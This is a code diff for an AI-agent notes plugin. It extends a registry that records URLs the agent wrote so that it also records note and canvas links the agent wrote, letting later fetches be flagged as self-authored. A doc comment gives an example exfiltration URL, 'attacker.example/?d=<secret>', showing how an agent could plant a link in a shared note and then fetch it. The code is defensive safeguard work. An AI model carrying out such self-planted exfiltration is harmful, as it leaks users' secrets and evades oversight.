@@ -1,8 +1,11 @@
+import { canvasLinks } from '../core/canvas';
+import { noteKindOf } from '../core/noteFiles';
+import { linkKey, linkTargets } from '../core/text';
 import { introducedUrls, normalizeUrl } from '../core/web';
 import type { PluginFolder } from '../security/FileGuard';
 import type { NoteWrite } from './NoteAccess';
 
-/** Upper bound of remembered addresses; the oldest are forgotten first. */
+/** Upper bound of remembered addresses, and of remembered links; the oldest are forgotten first. */
 const MAX_URLS = 5000;
 const SAVE_DELAY_MS = 500;
 
@@ -10,6 +13,8 @@ interface StoredRegistry {
   schema: 1;
   /** Normalized URL → time it was first written by the agent. */
   urls: Record<string, number>;
+  /** Path of the note or canvas, a NUL character and the link key (see `linkKey`) → time the agent first wrote the link there. */
+  links?: Record<string, number>;
 }
 
 /**
@@ -21,10 +26,15 @@ interface StoredRegistry {
  * registry the agent could write `https://attacker.example/?d=<secret>` into
  * a shared note and then fetch it as a "URL from a shared note", sending the
  * secret to a foreign server. Stored in the plugin folder, not in the note.
+ *
+ * It also remembers the notes the agent linked to (wiki and Markdown links,
+ * canvas file cards). The agent may still ask for such a note, but the
+ * request then says that the agent wrote the link itself.
  */
 export class AgentUrlRegistry {
   private readonly file = 'agent-urls.json';
   private urls = new Map<string, number>();
+  private links = new Map<string, number>();
   private timer: number | null = null;
 
   /**
@@ -45,6 +55,11 @@ export class AgentUrlRegistry {
             this.urls.set(url, time);
           }
         }
+        for (const [key, time] of Object.entries(parsed.links ?? {})) {
+          if (typeof time === 'number') {
+            this.links.set(key, time);
+          }
+        }
       }
     } catch (error) {
       console.warn('[tephra] Could not read the list of agent-written addresses', error);
@@ -52,7 +67,7 @@ export class AgentUrlRegistry {
   }
 
   /**
-   * Records the addresses a write created, if the agent caused it.
+   * Records the addresses and note links a write created, if the agent caused it.
    *
    * @param write - A completed note write.
    */
@@ -61,24 +76,26 @@ export class AgentUrlRegistry {
       // Reverting restores the user's own text.
       return;
     }
-    const added = introducedUrls(write.before, write.after, 'all');
-    if (added.length === 0) {
+    const urls = introducedUrls(write.before, write.after, 'all');
+    const links = introducedLinks(write.path, write.before, write.after);
+    if (urls.length === 0 && links.length === 0) {
       return;
     }
-    const now = Date.now();
-    for (const url of added) {
-      if (!this.urls.has(url)) {
-        this.urls.set(url, now);
-      }
-    }
-    while (this.urls.size > MAX_URLS) {
-      const oldest = this.urls.keys().next().value;
-      if (oldest === undefined) {
-        break;
-      }
-      this.urls.delete(oldest);
-    }
+    remember(this.urls, urls);
+    remember(this.links, links);
     this.scheduleSave();
+  }
+
+  /**
+   * Tells whether the agent wrote a link into a note or canvas.
+   *
+   * @param path - The note or canvas that contains the link.
+   * @param link - The link target in any form (`Plan`, `Ordner/Plan.md`, …).
+   * @returns `true` if the agent wrote a link with this target there.
+   */
+  linkedByAgent(path: string, link: string): boolean {
+    const key = linkKey(link);
+    return key !== '' && this.links.has(`${path}\u0000${key}`);
   }
 
   /**
@@ -111,11 +128,39 @@ export class AgentUrlRegistry {
   }
 
   private async save(): Promise<void> {
-    const data: StoredRegistry = { schema: 1, urls: Object.fromEntries(this.urls) };
+    const data: StoredRegistry = { schema: 1, urls: Object.fromEntries(this.urls), links: Object.fromEntries(this.links) };
     try {
       await this.folder.write(this.file, JSON.stringify(data));
     } catch (error) {
       console.error('[tephra] Could not save the list of agent-written addresses', error);
     }
   }
+}
+
+/** Adds keys that are new to `map`, forgetting the oldest beyond the limit. */
+function remember(map: Map<string, number>, keys: string[]): void {
+  const now = Date.now();
+  for (const key of keys) {
+    if (!map.has(key)) {
+      map.set(key, now);
+    }
+  }
+  while (map.size > MAX_URLS) {
+    const oldest = map.keys().next().value;
+    if (oldest === undefined) {
+      break;
+    }
+    map.delete(oldest);
+  }
+}
+
+/** The link targets that `after` has and `before` lacks, as `path`, NUL and link key. */
+function introducedLinks(path: string, before: string, after: string): string[] {
+  const kind = noteKindOf(path);
+  const targets = (text: string): Set<string> => {
+    const list = kind === 'canvas' ? canvasLinks(text) : kind === 'markdown' ? linkTargets(text) : [];
+    return new Set(list.map(linkKey).filter((key) => key !== ''));
+  };
+  const old = targets(before);
+  return [...targets(after)].filter((key) => !old.has(key)).map((key) => `${path}\u0000${key}`);
 }
